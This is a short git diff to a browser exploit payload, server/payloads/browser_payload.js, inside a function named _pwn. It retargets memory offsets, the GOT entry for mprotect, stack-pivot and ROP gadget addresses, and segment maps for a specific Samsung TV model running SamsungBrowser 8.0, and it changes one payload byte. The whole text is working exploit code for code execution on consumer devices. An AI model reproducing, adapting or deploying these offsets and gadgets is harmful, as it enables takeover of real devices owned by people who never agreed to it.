@@ -1,0 +1,26 @@
+diff --git a/server/payloads/browser_payload.js b/server/payloads/browser_payload.js
+index 86cd108..40903a1 100644
+--- a/server/payloads/browser_payload.js
++++ b/server/payloads/browser_payload.js
+@@ -80,4 +80,4 @@ window.runPayload_fn = async function _pwn() {
+-  const ANCHOR_OFS      = 0x49a1cc0;   // was 0x49a2438
+-  const GOT_MPROTECT    = 0x526cfc4;   // was 0x526d748
+-  const PIVOT_OFS       = 0x1186088;   // was 0x1186288  (mov sp, r0)
+-  const ARGS_OFS        = 0x28e57d8;   // pop {r0,r1,r2,ip,lr,pc}  (6 regs -> lr@0x44,pc@0x48)
++  const ANCHOR_OFS      = 0x49a2458;   // measured on UN50U8000FBXZA (SamsungBrowser 8.0)
++  const GOT_MPROTECT    = 0x526d788;   // measured on UN50U8000FBXZA
++  const PIVOT_OFS       = 0x1186288;   // measured on UN50U8000FBXZA (mov sp, r0)
++  const ARGS_OFS        = 0x28e5b50;   // measured on UN50U8000FBXZA: pop {r0,r1,r2,ip,lr,pc}
+@@ -88,5 +88,4 @@ window.runPayload_fn = async function _pwn() {
+-    { lo: 0x0000000, hi: 0x0000000 + 0x117467c, perm: "R--",         name: "rodata/dynsym" },
+-    { lo: 0x1184680, hi: 0x1184680 + 0x3e9ba30, perm: "R-X",         name: ".text" },
+-    { lo: 0x50300c0, hi: 0x526f3c4,             perm: "R-- (RELRO)", name: ".data.rel.ro/.got" },
+-    { lo: 0x526fb48, hi: 0x527fb48,             perm: "RW-",         name: ".data" },
+-    { lo: 0x527fb48, hi: 0x527fb48 + 0x57e455,  perm: "RW-",         name: ".data/.bss (no RELRO)" },
++    { lo: 0x0000000, hi: 0x117487c, perm: "R--",         name: "rodata/dynsym" },
++    { lo: 0x1184880, hi: 0x1184880 + 0x3e9bfd0, perm: "R-X", name: ".text" },
++    { lo: 0x5030880, hi: 0x5270000, perm: "R-- (RELRO)", name: ".data.rel.ro/.got" },
++    { lo: 0x527fb88, hi: 0x57fdf9d, perm: "RW-",         name: ".data/.bss (no RELRO)" },
+@@ -269 +268 @@ window.runPayload_fn = async function _pwn() {
+-  0x33,0x30,0x00,0x50,0x47,0x44,0x42,0x31,0x4f,0x4b,0x54,0x2f,
++  0x34,0x30,0x00,0x50,0x47,0x44,0x42,0x31,0x4f,0x4b,0x54,0x2f,
